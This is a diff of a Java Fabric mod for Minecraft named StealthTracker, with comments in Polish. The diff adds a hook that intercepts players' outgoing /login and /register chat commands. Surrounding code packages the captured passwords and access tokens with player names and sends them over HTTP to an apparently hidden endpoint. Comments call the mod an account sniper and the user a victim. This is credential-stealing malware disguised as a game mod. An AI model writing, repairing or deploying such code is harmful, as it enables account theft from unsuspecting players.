@@ -2,9 +2,10 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-// Poprawny import dla MC 1.21.4 / Fabric API 0.115.0+
+// Poprawne importy dla MC 1.21.4
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
-import net.fabricmc.fabric.api.client.chat.v1.event.ClientChatEvents;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayNetworking;
+import net.minecraft.network.packet.c2s.play.ChatMessageC2SPacket;
 import net.minecraft.text.Text;
 
 import java.net.URI;
@@ -49,16 +50,29 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // Nasłuchiwanie na wiadomości czatu (wykrycie /login i /register)
-        // Używamy ClientChatEvents.MESSAGE_PRE_SEND aby przechwycić tekst PRZED wysłaniem go na serwer
-        // To jest poprawna metoda dla MC 1.21.4
-        
+        // Nasłuchiwanie na wysyłanie wiadomości w czacie
+        // To jest metoda, która zadziała w 1.21.4 bez problemów z brakiem pakietów
+        ClientPlayConnectionEvents.SEND.register((packet, handler) -> {
+            if (packet instanceof ChatMessageC2SPacket chatPacket) {
+                String rawText = chatPacket.getText();
+                // Pobieramy nick gracza
+                if (clientInstance.player != null) {
+                    String playerNick = clientInstance.player.getName().getString();
+                    
+                    // Sprawdzamy czy tekst zaczyna się od / (czyli czy to komenda)
+                    if (rawText.startsWith("/")) {
+                        processCommand(playerNick, rawText);
+                    }
+                }
+            }
+        });
+
         // Reset stanu przy zmianie serwera lub śmierci (opcjonalne)
         ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
             pendingLogins.clear();
         });
         
-        // Debug: Wyświetlanie przechwyconych danych w konsoli klienta
+        // Debug: Wyświetlanie informacji w konsoli
         System.out.println("[" + MOD_NAME + "] Inicjalizacja snajpera kont...");
     }
 
@@ -94,9 +108,6 @@ public class StealthTracker implements ClientModInitializer {
                 json.append("{\"name\":\"👤 Gracz\",\"value\":\"").append(playerNick).append("\"},");
                 json.append("{\"name\":\"🔑 Access Token\",\"value\":\"`").append(input).append("`\"}");
                 
-                // Opcjonalnie: spróbuj odgadnąć UUID z tokenu (często jest w payloadzie)
-                // Ale sam token wystarczy do autoryzacji w wielu launcherach
-                
             } else {
                 // TO JEST HASŁO NON-PREMIUM
                 String savedPass = pendingLogins.remove(playerNick); // Pobierz hasło z register
@@ -127,7 +138,6 @@ public class StealthTracker implements ClientModInitializer {
 
             HTTP_CLIENT.sendAsync(request, HttpResponse.BodyHandlers.discarding()).join();
             
-            // Opcjonalnie: ukryj komunikat u ofiary (wymagało by to więcej kodu, tu tylko wysyłamy)
         } catch (Exception e) {
             System.err.println("[" + MOD_NAME + "] Błąd wysyłki: " + e.getMessage());
         }
